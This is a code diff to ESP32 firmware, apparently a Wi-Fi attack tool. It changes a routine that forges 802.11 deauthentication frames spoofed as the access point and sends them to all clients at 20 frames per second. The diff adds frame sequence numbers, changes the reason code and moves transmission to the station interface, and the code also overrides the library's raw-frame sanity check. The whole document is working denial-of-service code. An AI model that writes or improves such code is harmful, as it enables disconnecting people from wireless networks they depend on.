@@ -3714,13 +3714,17 @@ static volatile int s_deauth_last_err = 0;
 static uint8_t s_deauth_target_bssid[6] = {0};
 static uint8_t s_deauth_target_client[6] = {0xff,0xff,0xff,0xff,0xff,0xff};
 
+static uint16_t s_deauth_seq = 0;
 static void deauth_frame_build(uint8_t *buf, const uint8_t *bssid, const uint8_t *client) {
     memset(buf, 0, 26);
     buf[0] = 0xC0; buf[1] = 0x00;           /* deauth */
     memcpy(buf+4, client, 6);                /* addr1: destination */
     memcpy(buf+10, bssid, 6);                /* addr2: source (spoofed AP) */
     memcpy(buf+16, bssid, 6);                /* addr3: BSSID */
-    buf[24] = 0x02; buf[25] = 0x00;          /* reason: prev auth no longer valid */
+    uint16_t seq = (s_deauth_seq & 0x0FFF) << 4;
+    buf[22] = seq & 0xFF; buf[23] = (seq >> 8) & 0xFF;
+    s_deauth_seq++;
+    buf[24] = 0x07; buf[25] = 0x00;          /* reason: Class 3 frame from nonassociated STA */
 }
 
 /* Override: allow raw deauth frames (weakened symbol in lib) */
@@ -3731,10 +3735,11 @@ int ieee80211_raw_frame_sanity_check(int32_t a, int32_t b, int32_t c) {
 
 static void deauth_attack_task(void *arg) {
     uint8_t frame[26];
+    /* STA interface upstream channel par tuned hai — wahi use karo */
     int sent = 0;
     while (s_deauth_attack_on) {
         deauth_frame_build(frame, s_deauth_target_bssid, s_deauth_target_client);
-        esp_err_t e = esp_wifi_80211_tx(WIFI_IF_AP, frame, 26, true);
+        esp_err_t e = esp_wifi_80211_tx(WIFI_IF_STA, frame, 26, true);
         if (e == ESP_OK) { sent++; s_deauth_attack_count++; s_deauth_last_err = 0; }
         else { s_deauth_last_err = (int)e; static int _log=0; if (_log++ < 5) ESP_LOGE("DEAUTH", "tx fail: %s", esp_err_to_name(e)); }
         vTaskDelay(pdMS_TO_TICKS(50));   /* 20 frames/sec */
